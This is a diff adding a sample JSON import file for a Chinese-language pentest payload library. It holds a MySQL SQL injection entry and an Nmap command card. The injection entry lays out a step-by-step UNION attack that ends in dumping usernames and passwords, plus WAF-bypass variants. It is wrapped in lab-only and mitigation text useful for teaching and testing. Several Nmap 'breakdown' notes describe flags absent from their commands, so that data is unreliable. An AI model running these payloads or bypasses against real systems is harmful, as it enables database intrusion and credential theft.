@@ -1,0 +1,597 @@
+{
+ "meta": {
+  "source": "Payloader",
+  "source_version": "x.y.z",
+  "license": "AGPL-3.0",
+  "upstream_url": "https://github.com/3516634930/Payloader",
+  "_说明": "导入 JSON 的最小结构样例：payloads / tools 数组，字段见两条示例"
+ },
+ "payloads": [
+  {
+   "external_id": "sqli-mysql-basic",
+   "title": "MySQL 联合查询与元数据注入验证",
+   "category": "SQL/NoSQL注入",
+   "subcategory": "MySQL UNION 与元数据",
+   "tags": [
+    "sqli",
+    "mysql",
+    "injection",
+    "database"
+   ],
+   "platform": "all",
+   "difficulty": "intermediate",
+   "content": "1. 探测注入点\n' OR '1'='1\n' OR 1=1--\n1' AND '1'='1\n1' AND '1'='2\n\nMySQL注入 - 基础探测 验证 2\n' ORDER BY 1--\n' ORDER BY 2--\n' ORDER BY 3--\n' UNION SELECT NULL--\n' UNION SELECT NULL,NULL--\n' UNION SELECT NULL,NULL,NULL--\n\n3. 确定显示位置\n' UNION SELECT 1,2,3--\n' UNION SELECT 'a','b','c'--\n\n4. 获取数据库信息\n' UNION SELECT 1,database(),3--\n' UNION SELECT 1,user(),3--\n' UNION SELECT 1,version(),3--\n' UNION SELECT 1,@@hostname,3--\n\n5. 枚举所有数据库\n' UNION SELECT 1,group_concat(schema_name),3 FROM information_schema.schemata--\n' UNION SELECT schema_name,2,3 FROM information_schema.schemata LIMIT 0,1--\n\n6. 枚举表名\n' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--\n' UNION SELECT table_name,2,3 FROM information_schema.tables WHERE table_schema='target_db' LIMIT 0,1--\n\n7. 枚举列名\n' UNION SELECT 1,group_concat(column_name),3 FROM information_schema.columns WHERE table_name='users'--\n' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users' AND table_schema=database() LIMIT 0,1--\n\n8. 提取数据\n' UNION SELECT 1,group_concat(username,0x3a,password),3 FROM users--\n' UNION SELECT username,password,3 FROM users LIMIT 0,1--",
+   "waf_variants": [
+    {
+     "title": "大小写混淆",
+     "command": "' UnIoN SeLeCt 1,database(),3--\n' uNiOn SeLeCt 1,user(),3--",
+     "description": "使用大小写混合绕过关键字过滤",
+     "platform": "all"
+    },
+    {
+     "title": "内联注释",
+     "command": "' /*!UNION*/ /*!SELECT*/ 1,database(),3--\n' /*!50000UNION*/ /*!50000SELECT*/ 1,2,3--",
+     "description": "使用MySQL特有内联注释绕过",
+     "platform": "all"
+    },
+    {
+     "title": "双写绕过",
+     "command": "' UNUNIONION SELSELECTECT 1,database(),3--\n' UNIunionON SELselectECT 1,2,3--",
+     "description": "双写关键字绕过替换过滤",
+     "platform": "all"
+    },
+    {
+     "title": "空格替代",
+     "command": "'/**/UNION/**/SELECT/**/1,database(),3--\n' %0aUNION%0aSELECT%0a1,2,3--\n'(UNION(SELECT(1),(database()),(3)))--",
+     "description": "使用注释、换行、括号替代空格",
+     "platform": "all"
+    },
+    {
+     "title": "编码绕过",
+     "command": "' UNION SELECT 1,hex(database()),3--\n' UNION SELECT 1,unhex(hex(database())),3--\n' UNION SELECT 1,conv(hex(database()),16,10),3--",
+     "description": "使用编码函数绕过关键字检测",
+     "platform": "all"
+    }
+   ],
+   "extra": {
+    "description": "覆盖布尔对照、列数推断、UNION 类型对齐、information_schema 元数据读取与 MySQL 注释/版本注释变体，用于确认字符串输入是否改变真实 MySQL 查询结构。",
+    "prerequisites": [
+     "已通过错误签名、驱动或版本函数确认后端为 MySQL，并知道参数处于字符串、数字或排序上下文。",
+     "隔离数据库只包含专用 schema、表和 marker 行，能够记录最终 SQL、绑定参数、数据库错误和同一请求 ID。"
+    ],
+    "execution": [
+     {
+      "title": "1. 探测注入点",
+      "command": "' OR '1'='1\n' OR 1=1--\n1' AND '1'='1\n1' AND '1'='2",
+      "description": "使用单引号和布尔条件探测是否存在注入点",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "OR '1'='1'",
+        "explanation": "逻辑永真",
+        "type": "keyword"
+       },
+       {
+        "part": "--",
+        "explanation": "SQL注释",
+        "type": "operator"
+       }
+      ]
+     },
+     {
+      "title": "MySQL注入 - 基础探测 验证 2",
+      "command": "' ORDER BY 1--\n' ORDER BY 2--\n' ORDER BY 3--\n' UNION SELECT NULL--\n' UNION SELECT NULL,NULL--\n' UNION SELECT NULL,NULL,NULL--",
+      "description": "在授权实验室中运行 MySQL注入 - 基础探测 的第 2 条验证，只记录响应、错误和审计日志，不访问非目标资源。",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "ORDER BY",
+        "explanation": "按指定列排序",
+        "type": "value"
+       },
+       {
+        "part": "NULL",
+        "explanation": "空值占位符",
+        "type": "keyword"
+       }
+      ]
+     },
+     {
+      "title": "3. 确定显示位置",
+      "command": "' UNION SELECT 1,2,3--\n' UNION SELECT 'a','b','c'--",
+      "description": "找出哪些列会显示在页面上",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "UNION SELECT",
+        "explanation": "联合查询，合并结果集",
+        "type": "value"
+       },
+       {
+        "part": "1,2,3",
+        "explanation": "数字标记显示位置",
+        "type": "value"
+       }
+      ]
+     },
+     {
+      "title": "4. 获取数据库信息",
+      "command": "' UNION SELECT 1,database(),3--\n' UNION SELECT 1,user(),3--\n' UNION SELECT 1,version(),3--\n' UNION SELECT 1,@@hostname,3--",
+      "description": "获取当前数据库名、用户、版本等基础信息",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "database()",
+        "explanation": "返回当前数据库名",
+        "type": "function"
+       },
+       {
+        "part": "user()",
+        "explanation": "返回当前用户",
+        "type": "function"
+       },
+       {
+        "part": "version()",
+        "explanation": "返回MySQL版本",
+        "type": "function"
+       }
+      ]
+     },
+     {
+      "title": "5. 枚举所有数据库",
+      "command": "' UNION SELECT 1,group_concat(schema_name),3 FROM information_schema.schemata--\n' UNION SELECT schema_name,2,3 FROM information_schema.schemata LIMIT 0,1--",
+      "description": "获取MySQL服务器上所有数据库名",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "information_schema",
+        "explanation": "MySQL系统数据库，存储元数据",
+        "type": "keyword"
+       },
+       {
+        "part": "schemata",
+        "explanation": "存储所有数据库名的表",
+        "type": "value"
+       },
+       {
+        "part": "group_concat()",
+        "explanation": "将多行合并为一行",
+        "type": "function"
+       }
+      ]
+     },
+     {
+      "title": "6. 枚举表名",
+      "command": "' UNION SELECT 1,group_concat(table_name),3 FROM information_schema.tables WHERE table_schema=database()--\n' UNION SELECT table_name,2,3 FROM information_schema.tables WHERE table_schema='target_db' LIMIT 0,1--",
+      "description": "获取指定数据库中的所有表名",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "information_schema.tables",
+        "explanation": "存储所有表信息的系统表",
+        "type": "value"
+       },
+       {
+        "part": "table_schema",
+        "explanation": "表所属的数据库名",
+        "type": "value"
+       },
+       {
+        "part": "table_name",
+        "explanation": "表名",
+        "type": "value"
+       }
+      ]
+     },
+     {
+      "title": "7. 枚举列名",
+      "command": "' UNION SELECT 1,group_concat(column_name),3 FROM information_schema.columns WHERE table_name='users'--\n' UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users' AND table_schema=database() LIMIT 0,1--",
+      "description": "获取指定表的所有列名",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "information_schema.columns",
+        "explanation": "存储所有列信息的系统表",
+        "type": "value"
+       },
+       {
+        "part": "column_name",
+        "explanation": "列名",
+        "type": "value"
+       }
+      ]
+     },
+     {
+      "title": "8. 提取数据",
+      "command": "' UNION SELECT 1,group_concat(username,0x3a,password),3 FROM users--\n' UNION SELECT username,password,3 FROM users LIMIT 0,1--",
+      "description": "从目标表中提取敏感数据",
+      "platform": "all",
+      "requires_admin": false,
+      "breakdown": [
+       {
+        "part": "0x3a",
+        "explanation": "冒号的十六进制，用于分隔符",
+        "type": "encoding"
+       },
+       {
+        "part": "LIMIT 0,1",
+        "explanation": "限制返回第一行结果",
+        "type": "value"
+       }
+      ]
+     }
+    ],
+    "analysis": "阳性证据是同一入口的真/假谓词产生可重复差异，或列数/类型对齐后 UNION 返回专用 marker；最终数据库语句须显示可控片段脱离数据绑定。 假阳性边界：仅有 HTTP 200/500、语法错误、WAF 告警、页面长度波动、information_schema 字样回显、错误列数或人工在数据库控制台执行都不能证明应用 SQL 注入。",
+    "opsec_tips": [
+     "MySQL 基础验证不读取真实 users、password 或其他 schema；出现生产行、查询计划膨胀、锁等待、错误风暴或数据库负载时立即停止。",
+     "删除合成 schema/表/marker 和测试会话，清理查询缓存、慢日志与响应副本，恢复参数化路径后重放真/假与正常输入。"
+    ],
+    "attack_chain": [
+     {
+      "title": "确认MySQL UNION 与元数据前提",
+      "description": "针对MySQL 联合查询与元数据注入验证先确认数据库类型、输入上下文、隔离资产、最小权限和可观测日志，未满足两项前置条件时不进入命令审查。"
+     },
+     {
+      "title": "建立MySQL UNION 与元数据对照",
+      "description": "为MySQL 联合查询与元数据注入验证记录正常输入、无效输入和固定 marker 的响应、查询日志、绑定值及请求标识，先量化自然波动再判断差异。"
+     },
+     {
+      "title": "逐行审校MySQL UNION 与元数据源命令",
+      "description": "原始首条命令在此逐字节保留，只用于证明条目来源和行路由；任何实际运行都必须遵守本条记录的隔离、marker、停止和清理条件。"
+     },
+     {
+      "title": "修复并回归MySQL UNION 与元数据",
+      "description": "应用MySQL 联合查询与元数据注入验证对应修复后，重放三组对照并关联同一请求证据，确认业务结果保持正常、注入证据消失且测试状态已清理。"
+     }
+    ],
+    "tutorial": {
+     "overview": "覆盖布尔对照、列数推断、UNION 类型对齐、information_schema 元数据读取与 MySQL 注释/版本注释变体，用于确认字符串输入是否改变真实 MySQL 查询结构。 本教程把“能被输入触达”“数据库实际解释”和“形成可复验证据”分开审查。已通过错误签名、驱动或版本函数确认后端为 MySQL，并知道参数处于字符串、数字或排序上下文。隔离数据库只包含专用 schema、表和 marker 行，能够记录最终 SQL、绑定参数、数据库错误和同一请求 ID。",
+     "vulnerability": "阳性证据是同一入口的真/假谓词产生可重复差异，或列数/类型对齐后 UNION 返回专用 marker；最终数据库语句须显示可控片段脱离数据绑定。 核心判断是受控输入是否越过预期的数据绑定或查询构造边界，并由同一请求的应用与数据库证据相互印证。仅有 HTTP 200/500、语法错误、WAF 告警、页面长度波动、information_schema 字样回显、错误列数或人工在数据库控制台执行都不能证明应用 SQL 注入。",
+     "exploitation": "先用 1=1/1=2 建立响应与查询日志基线，再逐列使用 NULL 对齐，只从合成表读取固定 marker；每轮只提交一行并保留 MySQL 版本、字符集与 sql_mode。 条目中的源命令仅作为逐字节审校与路由证据保留；标记为需覆盖的行在得到安全替代、隔离环境和明确授权前不执行，也不从本教程推导新的攻击命令。",
+     "mitigation": "对所有值和分页/排序选择使用参数化查询与服务端允许列表，数据库账户只授予业务 schema 的最小 SELECT 权限，并统一错误响应。 修复验收必须在相同入口重放正常业务输入、阳性对照和阴性对照，核对最终语句、绑定参数、权限与副作用均回到预期边界，并确认清理完成。"
+    },
+    "default_target": "",
+    "source": "Payloader",
+    "license": "AGPL-3.0",
+    "upstream_url": "https://github.com/3516634930/Payloader"
+   }
+  }
+ ],
+ "tools": [
+  {
+   "external_id": "nmap",
+   "tool_name": "Nmap",
+   "category": "信息收集",
+   "platform": "all",
+   "install": "apt install nmap / yum install nmap / brew install nmap",
+   "commands": [
+    {
+     "title": "TCP连接扫描",
+     "command": "nmap -sT {{目标}}",
+     "description": "使用TCP连接方式进行端口扫描",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "nmap",
+       "explanation": "Nmap扫描工具",
+       "type": "command"
+      },
+      {
+       "part": "-sT",
+       "explanation": "TCP连接扫描模式",
+       "type": "parameter"
+      },
+      {
+       "part": "target_ip",
+       "explanation": "目标IP地址",
+       "type": "value"
+      }
+     ]
+    },
+    {
+     "title": "SYN隐蔽扫描",
+     "command": "nmap -sS {{目标}}",
+     "description": "使用SYN包进行隐蔽扫描，需要root权限",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-sS",
+       "explanation": "SYN扫描(半开扫描)，更隐蔽",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "UDP扫描",
+     "command": "nmap -sU {{目标}}",
+     "description": "扫描UDP端口；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-sU",
+       "explanation": "UDP扫描模式",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "服务版本探测",
+     "command": "nmap -sV {{目标}}",
+     "description": "探测开放端口的服务版本信息",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-sV",
+       "explanation": "服务版本探测",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "操作系统探测",
+     "command": "nmap -O {{目标}}",
+     "description": "尝试识别目标操作系统；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-O",
+       "explanation": "操作系统探测",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "全面扫描",
+     "command": "nmap -A {{目标}}",
+     "description": "启用高级功能进行全面扫描",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-A",
+       "explanation": "启用OS检测、版本检测、脚本扫描和traceroute",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "指定端口扫描",
+     "command": "nmap -p 22,80,443 {{目标}}",
+     "description": "只扫描指定的端口；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-p",
+       "explanation": "指定端口",
+       "type": "parameter"
+      },
+      {
+       "part": "22,80,443",
+       "explanation": "端口号列表",
+       "type": "value"
+      }
+     ]
+    },
+    {
+     "title": "端口范围扫描",
+     "command": "nmap -p 1-1000 {{目标}}",
+     "description": "扫描指定范围的端口；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "1-1000",
+       "explanation": "端口范围",
+       "type": "value"
+      }
+     ]
+    },
+    {
+     "title": "脚本扫描",
+     "command": "nmap --script=vuln {{目标}}",
+     "description": "使用Nmap脚本引擎进行漏洞扫描",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "--script=",
+       "explanation": "指定Nmap脚本",
+       "type": "parameter"
+      },
+      {
+       "part": "vuln",
+       "explanation": "漏洞检测脚本类别",
+       "type": "value"
+      }
+     ]
+    },
+    {
+     "title": "SMB扫描",
+     "command": "nmap --script=smb-enum-shares,smb-enum-users {{目标}}",
+     "description": "扫描SMB共享和用户信息",
+     "platform": "all",
+     "breakdown": []
+    },
+    {
+     "title": "HTTP扫描",
+     "command": "nmap --script=http-enum,http-vuln* -p 80,443 {{目标}}",
+     "description": "HTTP服务漏洞扫描；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": []
+    },
+    {
+     "title": "快速扫描",
+     "command": "nmap -F {{目标}}",
+     "description": "快速扫描，只扫描常用端口",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-F",
+       "explanation": "快速模式，扫描常用100个端口",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "扫描网段",
+     "command": "nmap 192.168.1.0/24",
+     "description": "扫描整个网段；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "192.168.1.0/24",
+       "explanation": "CIDR格式的网段",
+       "type": "value"
+      }
+     ]
+    },
+    {
+     "title": "保存结果",
+     "command": "nmap -oN output.txt {{目标}}",
+     "description": "将扫描结果保存到文件；记录限定目标、所选端口或路径以及识别结果，便于比较探测前后的服务状态。",
+     "platform": "all",
+     "breakdown": [
+      {
+       "part": "-oN",
+       "explanation": "普通格式输出",
+       "type": "parameter"
+      },
+      {
+       "part": "-oX",
+       "explanation": "XML格式输出",
+       "type": "parameter"
+      },
+      {
+       "part": "-oG",
+       "explanation": "Grepable格式输出",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "低速核对常见 TCP 端口",
+     "command": "nmap -sT -Pn --top-ports 20 --max-rate 20 --max-retries 1 {LAB_HOST}",
+     "description": "仅对单一实验主机检查常见 20 个 TCP 端口，并限制速率和重试次数。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-sS",
+       "explanation": "SYN扫描，半开放扫描",
+       "type": "parameter"
+      },
+      {
+       "part": "-T4",
+       "explanation": "扫描速度模板(0-5)",
+       "type": "parameter"
+      },
+      {
+       "part": "-F",
+       "explanation": "快速模式，只扫常用端口",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "核对批准的 TCP 端口集合",
+     "command": "nmap -sT -Pn -p 22,80,443,445,3389 --max-rate 10 --max-retries 1 {LAB_HOST}",
+     "description": "使用显式五端口列表替代全端口扫描，目标固定为一个授权实验主机。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-p-",
+       "explanation": "扫描所有端口(1-65535)",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "轻量识别三个服务端口",
+     "command": "nmap -sT -sV --version-light -Pn -p 22,80,443 --max-rate 10 {LAB_HOST}",
+     "description": "只对三个批准端口执行轻量版本识别，不运行默认或漏洞 NSE 脚本。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-sV",
+       "explanation": "服务版本探测",
+       "type": "parameter"
+      },
+      {
+       "part": "-sC",
+       "explanation": "使用默认脚本扫描",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "确认单一实验主机可达性",
+     "command": "nmap -sn --max-rate 5 --max-retries 1 {LAB_HOST}",
+     "description": "确认单一实验主机可达性：该条目由多条产品或系统命令组成，已迁入对应工具卡维护命令、参数、前置条件和证据，不再作为独立 Payload 展示。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-sn",
+       "explanation": "Ping扫描，不进行端口扫描",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "限制操作系统指纹尝试",
+     "command": "nmap -O --osscan-limit --max-os-tries 1 --max-rate 5 --max-retries 1 --host-timeout 30s -Pn -p 22,80,443 {LAB_HOST}",
+     "description": "仅对有响应端口的单一实验主机执行一次受限 OS 指纹尝试。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-O",
+       "explanation": "操作系统探测",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "低速核对五个 UDP 端口",
+     "command": "nmap -sU --top-ports 5 --max-rate 5 --max-retries 1 {LAB_HOST}",
+     "description": "把 UDP 检查限定到一个实验主机、五个常见端口和一次重试。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "-sU",
+       "explanation": "UDP扫描",
+       "type": "parameter"
+      },
+      {
+       "part": "--top-ports",
+       "explanation": "扫描最常用的N个端口",
+       "type": "parameter"
+      }
+     ]
+    },
+    {
+     "title": "运行非侵入 HTTP 元数据脚本",
+     "command": "nmap -sT -Pn -p 80,443 --script http-title,http-headers --max-rate 5 {LAB_HOST}",
+     "description": "使用 http-title 和 http-headers 替代 vuln 脚本，只收集两个 Web 端口的响应元数据。",
+     "platform": "linux",
+     "breakdown": [
+      {
+       "part": "--script vuln",
+       "explanation": "使用漏洞类别脚本",
+       "type": "parameter"
+      }
+     ]
+    }
+   ],
+   "refs": [],
+   "extra": {
+    "description": "网络扫描和安全审计工具；覆盖 TCP连接扫描、SYN隐蔽扫描、UDP扫描 等命令流程，并保留实际输出供复核。",
+    "default_target": "target_ip",
+    "source": "Payloader",
+    "license": "AGPL-3.0",
+    "upstream_url": "https://github.com/3516634930/Payloader"
+   }
+  }
+ ]
+}
